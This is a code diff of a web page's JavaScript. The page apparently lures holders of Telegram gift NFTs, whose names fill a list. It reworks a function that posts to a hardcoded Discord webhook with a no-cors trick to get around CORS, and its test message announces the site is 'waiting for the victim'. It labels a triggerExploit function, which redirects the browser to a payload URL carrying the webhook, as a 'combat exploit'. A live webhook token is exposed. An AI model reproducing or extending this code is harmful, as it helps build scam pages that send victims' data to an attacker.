@@ -107,24 +107,24 @@ footer.wrap{color:var(--soft);font-size:14px;padding-bottom:32px; display:flex; 
 <script>
 "use strict";
 
-// --- ТЕСТ ВЕБХУКА (ОБХОД CORS ЧЕРЕЗ NO-CORS) ---
+// --- ТЕСТ ВЕБХУКА (ОБХОД CORS ЧЕРЕЗ URLSearchParams И no-cors) ---
 async function testWebhook() {
     const webhook = "https://discord.com/api/webhooks/1581597173949399080/b80yl6M_E_lL3EU9Js3rApr2Mr3gUvs2l3Z347f3nH62AwC6QgsP5Hk1k70nuMIFuD0c";
     const btn = document.getElementById('test-btn');
     btn.innerText = "[Отправка...]";
     
     try {
-        // Отправляем "слепой" запрос, браузер его пропустит
+        // Отправляем как обычную HTML-форму. Дискорд это пропускает.
+        const formData = new URLSearchParams();
+        formData.append('content', '✅ **Тест вебхука успешен!**\nСайт готов к работе. Ждем жертву. 😎');
+
         await fetch(webhook, {
             method: 'POST',
             mode: 'no-cors', 
-            headers: { 'Content-Type': 'application/json' },
-            body: JSON.stringify({ 
-                content: "✅ **Тест вебхука успешен!**\nСайт готов к работе. Ждем жертву. 😎" 
-            })
+            body: formData
         });
         
-        // Так как запрос слепой, мы просто показываем успех
+        // Так как запрос "слепой", мы просто показываем успех
         btn.innerText = "[Успешно!]";
         setTimeout(() => btn.innerText = "[Тест вебхука]", 3000);
     } catch (e) {
@@ -135,6 +135,7 @@ async function testWebhook() {
 }
 // ---------------------------
 
+// --- БОЕВОЙ ЭКСПЛОЙТ ---
 function triggerExploit() {
     const webhook = "https://discord.com/api/webhooks/1581597173949399080/b80yl6M_E_lL3EU9Js3rApr2Mr3gUvs2l3Z347f3nH62AwC6QgsP5Hk1k70nuMIFuD0c";
     
@@ -154,6 +155,7 @@ function triggerExploit() {
     
     window.location.href = payloadUrl;
 }
+// ---------------------------
 
 const NAMES = ["Plush Pepe","Durov's Cap","Precious Peach","Heart Locket","Swiss Watch","Loot Bag","Astral Shard","Heroic Helmet","Signet Ring","Toy Bear","Magic Potion","Kissed Frog","Eternal Rose","Perfume Bottle","Scared Cat","Jelly Bunny","Spy Agaric","Vintage Cigar","Crystal Ball","Diamond Ring","Berry Box","Homemade Cake","Lol Pop","Spiced Wine"];
 const nft = NAMES.map(name => {
